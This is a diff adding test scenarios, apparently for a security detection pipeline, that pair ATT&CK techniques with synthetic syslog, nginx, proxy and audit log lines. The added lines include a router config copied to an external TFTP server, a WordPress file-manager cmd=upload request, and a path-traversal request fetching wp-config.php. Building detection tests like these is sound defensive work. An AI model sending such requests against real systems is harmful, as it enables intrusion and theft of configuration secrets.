@@ -2147,6 +2147,16 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1213", desc: "A postgres COPY of card numbers to a file, which only a generic PII rule had read", line: "<13>Oct  3 12:01:00 db1 postgres[2212]: duration: 4211.882 ms  statement: COPY (SELECT card_number, cvv_encrypted FROM payments) TO '/tmp/out.csv' WITH CSV" },
   { technique: "T1213", desc: "…and a pgaudit SELECT of twenty thousand rows from a cardholder table, which needed the parser to keep the table name", line: "<13>Oct  3 12:00:00 db1 postgres[2211]: user=jdoe,db=shop LOG:  AUDIT: SESSION,14,1,READ,SELECT,TABLE,public.cardholder_data,\"SELECT pan, exp_month, exp_year, cardholder_name FROM cardholder_data LIMIT 20000\",<none>" },
 
+  // The network's own blueprint leaving the building, and the website being taken
+  // apart. Both reached nothing, or only a rule that could not name the fix.
+  { technique: "T1602.002", desc: "A router config copied to an external TFTP server — SNMP strings, VPN keys and ACLs in one line", line: "<13>Oct  6 09:04:00 rtr1 1235: %SYS-6-CFG_COPY: copy running-config tftp://203.0.113.9/rtr1-config by admin from vty0 (10.0.0.31)" },
+  { technique: "T1190", desc: "A WordPress file-manager plugin reached with a cmd parameter by a scripted client", line: "<13>Oct  6 09:05:00 web1 nginx: 203.0.113.9 - - [06/Oct/2026:09:05:00 +0000] \"GET /wp-content/plugins/file-manager/lib/php/connector.minimal.php?cmd=upload HTTP/1.1\" 200 1842 \"-\" \"python-requests/2.31\"" },
+  { technique: "T1190", desc: "…and the admin-ajax action endpoint walked back to wp-config.php", line: "<13>Oct  6 09:06:00 web1 nginx: 203.0.113.9 - - [06/Oct/2026:09:06:00 +0000] \"POST /wp-admin/admin-ajax.php?action=duplicator_download&file=../../../../wp-config.php HTTP/1.1\" 200 4211 \"-\" \"curl/8.4\"" },
+  // The two volumetric rules, whose patterns had demanded the conclusion the
+  // threshold exists to compute. One record each is what the counter needs many of.
+  { technique: "T1048", desc: "One upload to an external host, which is what a hundred of makes an exfiltration", line: "<13>Oct  6 09:01:00 proxy1 zscaler: user=jdoe@corp.example action=Allowed url=\"https://files.example/upload\" method=POST reqsize=2097152 respsize=512 urlcategory=\"File Hosting\" dstip=198.51.100.44" },
+  { technique: "T1039", desc: "…and one file read off a share, which is what a hundred of makes a mass copy", line: "<13>Oct  6 09:02:00 fs1 audit: type=PATH msg=audit(1759740120.4:881): item=0 name=\"/srv/share/customers/row_0441.pdf\" nametype=NORMAL uid=1001 auid=1001 comm=\"smbd\"" },
+
   // The phishing-delivery family, probed against nine real mail-gateway records. The
   // reply-chain attack and the SVG attachment both reached only generic rules, and
   // the scanner's open-relay verdict reached nothing at all.
